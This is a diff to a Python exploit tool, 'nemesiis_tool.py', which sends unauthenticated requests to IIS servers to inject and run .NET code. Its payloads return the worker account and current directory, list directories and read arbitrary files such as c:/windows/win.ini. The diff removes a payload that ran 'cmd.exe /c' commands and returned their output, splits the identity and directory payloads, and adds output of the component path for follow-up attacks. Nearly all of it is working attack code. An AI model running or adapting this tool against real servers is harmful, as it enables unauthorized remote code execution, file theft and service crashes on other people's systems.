@@ -19,6 +19,7 @@ and exploitation attempts can crash the IIS worker (availability impact).
 Usage:
     python3 nemesiis_tool.py https://target --detect          # confirm exposure
     python3 nemesiis_tool.py https://target --whoami           # prove code execution
+    python3 nemesiis_tool.py https://target --cwd              # worker's current directory
     python3 nemesiis_tool.py https://target --path c:/inetpub/wwwroot
     python3 nemesiis_tool.py https://target --read c:/windows/win.ini
     python3 nemesiis_tool.py https://target --probe            # measure segment limit
@@ -78,6 +79,13 @@ def build_code_echo(text, marker):
 
 
 def build_code_whoami(marker):
+    """Write the worker's identity, e.g. the app-pool account (RCE proof)."""
+    return wrap(_preamble(marker) + [
+        "r.Write(System.Security.Principal.WindowsIdentity.GetCurrent().Name)",
+    ])
+
+
+def build_code_cwd(marker):
     """Write the worker's current directory (filesystem-independent RCE proof)."""
     return wrap(_preamble(marker) + ["r.Write(System.IO.Directory.GetCurrentDirectory())"])
 
@@ -98,18 +106,6 @@ def build_code_read(path, marker):
     # C:\\Windows\\System32\\inetsrv), so prefer an absolute path.
     return wrap(_preamble(marker) + [
         "r.Write(System.IO.File.ReadAllText(" + vb_string(path) + "))",
-    ])
-
-
-def build_code_cmd(command, marker):
-    """Run 'cmd.exe /c <command>' and write its stdout to the response body."""
-    # ~330 chars: exceeds the default 260-byte segment limit; use --probe first.
-    return wrap(_preamble(marker) + [
-        "Dim i=New Diagnostics.ProcessStartInfo("
-        + vb_string("cmd") + "," + vb_string("/c " + command) + ")",
-        "i.UseShellExecute=False",
-        "i.RedirectStandardOutput=True",
-        "r.Write(Diagnostics.Process.Start(i).StandardOutput.ReadToEnd)",
     ])
 
 
@@ -404,25 +400,26 @@ def select_payload(args):
     if args.read is not None:
         no_quotes(args.read, "--read")
         return build_code_read(args.read, args.marker), f"read {args.read}"
-    if args.cmd is not None:
-        no_quotes(args.cmd, "--cmd")
-        return build_code_cmd(args.cmd, args.marker), f"cmd /c {args.cmd}"
     if args.whoami:
-        return build_code_whoami(args.marker), "identity (current directory)"
+        return build_code_whoami(args.marker), "worker identity"
+    if args.cwd:
+        return build_code_cwd(args.marker), "current working directory"
     return build_code(args.path, args.marker), f"listing of {args.path}"
 
 
-def report_hit(args, host, ver, what, body):
+def report_hit(args, host, ver, full, what, body):
     """Print the result of a successful hit according to the chosen action."""
     if args.detect:
         print(f"\n[+] VULNERABLE: {host} is exploitable via component {ver}.\n"
               f"    An unauthenticated request executed injected .NET code\n"
-              f"    (the {MARKER_HEADER} header was returned). No data was read.")
+              f"    (the {MARKER_HEADER} header was returned). No data was read.\n"
+              f"\n    Component directory (pass to --dir for follow-up actions):\n"
+              f"    {full}")
         return
 
     print(f"\n=== {what} on {host} (component {ver}) ===\n")
     out = body.strip()
-    if args.whoami or args.echo is not None or args.cmd is not None or args.read is not None:
+    if args.whoami or args.cwd or args.echo is not None or args.read is not None:
         print(out or "(empty body - the action threw or returned nothing)")
     elif out:
         print("\n".join(out.split("|")))
@@ -450,14 +447,13 @@ def parse_args():
     ap.add_argument("--detect", action="store_true",
                     help="detection only: shortest marker-header payload, no data read")
     ap.add_argument("--whoami", action="store_true",
-                    help="return the worker's identity/cwd (code-execution proof)")
+                    help="return the worker's identity, e.g. the app-pool account")
+    ap.add_argument("--cwd", action="store_true",
+                    help="return the worker's current working directory")
     ap.add_argument("--echo", metavar="TEXT",
                     help="write TEXT to the response body (no quotes)")
     ap.add_argument("--read", metavar="FILE",
                     help="read a file (use '/' not '\\\\'; prefer an absolute path)")
-    ap.add_argument("--cmd", metavar="COMMAND",
-                    help="run 'cmd.exe /c COMMAND' and capture stdout "
-                         "(~330 chars; exceeds the 260 default - check with --probe)")
     ap.add_argument("--probe", action="store_true",
                     help="measure the host's largest accepted code segment")
     ap.add_argument("--marker", default="NEMESIISpoc1", help="marker header value")
@@ -512,7 +508,7 @@ def main():
             print(f"        body[:300]: {body.strip().replace(chr(10), ' ')[:300]!r}")
 
         if hit:
-            report_hit(args, host, ver, what, body)
+            report_hit(args, host, ver, d, what, body)
             return 0
 
     print(MISS_HELP)
